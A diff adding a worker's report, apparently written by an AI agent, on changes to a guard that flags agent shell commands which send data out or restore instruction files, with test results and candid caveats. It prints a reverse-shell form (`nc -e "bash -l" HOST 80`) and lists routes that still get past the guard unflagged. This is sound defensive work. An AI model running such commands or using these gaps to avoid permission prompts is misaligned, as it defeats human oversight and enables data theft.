@@ -129,7 +129,28 @@ Tests: in `test_guard_hooks.py`, one test per point in the three places and a Lo
 
 ## Report
 
-(The worker writes this: what was built, what was run with real output, what stays open; the two questions answered.)
+Worker, 21 December 2026, Opus 5.5 high. Code: `3cf366d37be` and `093f1c5ea43` (VERSION 187). **"Done when" 3 is not met and 2 is not shown on the last commit**: see "Not run".
+
+- **Sends.** `send_roads.py` (new, rows only) is read by `outside.py` alone, which still owns "is this a send": `_road` (programs that always send), `_made` (a sent word holding `$…`, a backtick or `%X%`; where the answer is saved does not count), `_by_bash` (`/dev/tcp`, `/dev/udp`). `nc` and `ftp` became rows too.
+- **Git.** `git_index.py` (new) reads the index by hand as hostile data: at most 32 MiB and 500,000 entries, checksum checked, no path from it opened, links and network pointers refused; anything odd asks. `instructions._GIT_PUTS_BACK` says which verbs put tracked files back.
+- **Brief 350's leftovers.** The missing walkers are in `bash_reaches`' table; `"$(…)"/y` gets the cannot-read card.
+- **Lines, before and after:** `outside.py` 934, 934. `instructions.py` 416, 525. `bash_reaches.py` 208, 241. New: `git_index.py` 176 (the Approach said under 120), `send_roads.py` 106.
+- **Run on the code of `093f1c5ea43`** (before `zip(…)` became `pairwise(…)` for lint, the only later change): `test_outside` 125 passed, `test_outside_ways_around` 152, `test_guard_hooks -k 351` 20. `test_instructions` 249, on the same `instructions.py`. Commit hook: lint passed on both commits. Engine check: prints nothing.
+- **Run on `3cf366d37be` only, one file at a time:** guard_hooks 427 passed, 8 skipped, 1 xfailed; bash_reads 17; own_places 337, 1 skipped; folder 651; handed 793; handed_ordinary 192; outside 125; outside_ways_around 126; instructions 249; guard_actions 153, 22 skipped; import_cycles 3; tool_lines **5 failed**, 517 passed.
+- **`test_tool_lines`, not explained.** Its 5 live-registry tests failed in both full runs, each time straight after `test_guard_actions`. The file passed alone three times (522). I did not keep the error text, so I cannot say it is not ours.
+- **Red first.** On `main`'s code: 15 of the 20 hook tests fail (the 5 that pass are lines that must go), `test_instructions` cannot import `git_index`, 11 send rows fail. The second commit's rows were seen red on `3cf366d37be` (16 unit rows, 7 git lines), not run on `main`.
+- **Not run:** the last commit on the other 8 files and on the whole of `test_guard_hooks`; **the count of new cards**. `main`'s verdicts exist for 18,417 recorded lines in three places; the branch's were never made (time limit, then stopped on your word). What stands in for it: the 100 ordinary lines are a kept test, which passed in all three places on `3cf366d37be`.
+- **Kept tests:** none lost or changed, only the VERSION pin. Correction 3's four lines are kept with `main`'s verdicts; three of them already ask in some place on `main`, on other rules' cards.
+- **Surprising.** (1) `3cf366d37be` passed its tests and was still wrong: rereading it I found 12 sends and 7 git forms going with no card. Two were worse than `main` (`nc -e "bash -l" HOST 80` read as listening). `093f1c5ea43` closes them; review that commit hardest. (2) My first two tail rules each broke a kept test (`cd site && touch $PWD/a.txt`; `cp a.txt "$TMP/"` outside); the rule is now `main`'s plus `"$(…)"/y`. (3) `test_33…[ls -R . ; find … ; git worktree list]` failed once in a full run and passed after. (4) From a shell whose first `bash` is Windows' own, 11 `test_handed` spelling tests fail, on `main` too. (5) The hook was not found; I set `LEFTHOOK_BIN` for my own process and redid my one unpushed commit through it.
+- **Today's problem?** Yes for the forms tested. **The next change?** Easier: a program is one row in `send_roads.py`, a git verb one row in `_GIT_PUTS_BACK`. Harder: git's switches that take a value are now listed by hand, and a missing one shifts the address.
+
+**What stays open** (for known issues)
+
+- Git content from elsewhere can still write an instruction file with no card: `git checkout <branch>`, `merge`, `pull`, `rebase`, `cherry-pick`, `git reset --hard <commit>` at a path the index does not hold, a stash popped back. Telling it needs the repository's objects read. Owner `instructions.py`. A git alias is not read either.
+- Git that puts back an instruction file outside a Workspace goes, as every instruction write does there (brief 318).
+- A program the list does not name still sends with no card: `gawk`'s `/inet` files, `Start-BitsTransfer`, `msiexec URL`, `explorer URL`, a program written a moment ago, `npm install`, the engine's web tools. Owner `send_roads.py`.
+- Not judged, thought to be open: a made part in git's own settings (`git -c http.extraHeader="…$(…)" fetch`, `--server-option`), and a name inside a local address that changes the host (`http://localhost:$PORT` with `PORT=80@host`).
+- Asks though harmless (safe side): `$` inside single quotes; `cd` before a git command that puts back; `nc localhost http` (a port by name). The cannot-read card says all of the place is made, which is loose for `"$(…)"/y`.
 
 ## Verification
 
